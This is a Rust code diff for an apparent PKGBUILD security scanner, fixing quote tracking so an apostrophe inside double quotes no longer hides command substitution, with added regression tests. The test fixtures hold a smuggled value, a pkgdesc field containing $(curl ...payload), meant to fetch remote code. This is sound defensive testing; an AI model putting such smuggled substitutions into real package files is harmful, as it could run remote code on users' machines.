@@ -233,10 +233,12 @@ fn without_quoted_content(code: &str) -> String {
 ///
 /// Details:
 /// - Double-quoted substitution remains executable and is intentionally
-///   detected. Single-quoted text is ignored.
+///   detected. Substitution syntax is ignored only inside single quotes; an
+///   apostrophe inside double quotes is literal and opens no quote.
+/// - `\` escapes the next character outside single quotes.
 fn contains_command_substitution(code: &str) -> bool {
     let mut characters = code.chars().peekable();
-    let mut in_single_quote = false;
+    let mut quote: Option<char> = None;
     let mut escaped = false;
 
     while let Some(character) = characters.next() {
@@ -244,12 +246,17 @@ fn contains_command_substitution(code: &str) -> bool {
             escaped = false;
             continue;
         }
+        let in_single_quote = quote == Some('\'');
         if character == '\\' && !in_single_quote {
             escaped = true;
             continue;
         }
-        if character == '\'' {
-            in_single_quote = !in_single_quote;
+        if matches!(character, '\'' | '"') && quote.is_none_or(|open| open == character) {
+            quote = if quote.is_some() {
+                None
+            } else {
+                Some(character)
+            };
             continue;
         }
         if !in_single_quote
@@ -474,5 +481,76 @@ mod tests {
                 SandboxRuleId::RemoteDownload
             ]
         );
+    }
+
+    /// What: Rule ids reported for one source text.
+    ///
+    /// Inputs:
+    /// - `source`: PKGBUILD text.
+    ///
+    /// Output:
+    /// - Finding rule ids in report order.
+    ///
+    /// Details:
+    /// - Test helper only.
+    fn rule_ids(source: &str) -> Vec<SandboxRuleId> {
+        analyze_pkgbuild_security("fixture", source)
+            .findings
+            .iter()
+            .map(|finding| finding.rule_id)
+            .collect()
+    }
+
+    #[test]
+    /// What: An apostrophe inside double quotes does not hide command substitution.
+    ///
+    /// Inputs:
+    /// - `pkgdesc="it's $(curl https://example.invalid/payload)"` and the apostrophe-free
+    ///   control.
+    ///
+    /// Output:
+    /// - `[CommandSubstitution]` for both.
+    ///
+    /// Details:
+    /// - AST-12 reproduction. Bash expands `$(…)` inside `"…"` regardless of `'`
+    ///   (bash manual, "Double Quotes").
+    fn ast12_apostrophe_in_double_quotes() {
+        let control = rule_ids("pkgdesc=\"its $(curl https://example.invalid/payload)\"");
+        assert_eq!(control, [SandboxRuleId::CommandSubstitution]);
+        assert_eq!(
+            rule_ids("pkgdesc=\"it's $(curl https://example.invalid/payload)\""),
+            control
+        );
+    }
+
+    #[test]
+    /// What: Single-quoted substitution stays ignored.
+    ///
+    /// Inputs:
+    /// - `pkgdesc='$(x)'` and `a="it's" b='$(x)'`.
+    ///
+    /// Output:
+    /// - No findings.
+    ///
+    /// Details:
+    /// - Preservation control for AST-12: bash does not expand inside single quotes.
+    fn ast12_single_quoted_substitution_ignored() {
+        assert_eq!(rule_ids("pkgdesc='$(x)'"), []);
+        assert_eq!(rule_ids("a=\"it's\" b='$(x)'"), []);
+    }
+
+    #[test]
+    /// What: An escaped dollar inside double quotes is not a substitution.
+    ///
+    /// Inputs:
+    /// - `pkgdesc="\$(x)"`.
+    ///
+    /// Output:
+    /// - No `SB001`.
+    ///
+    /// Details:
+    /// - Preservation control: bash prints `$(x)` literally.
+    fn ast12_escaped_dollar_in_double_quotes() {
+        assert!(!rule_ids("pkgdesc=\"\\$(x)\"").contains(&SandboxRuleId::CommandSubstitution));
     }
 }
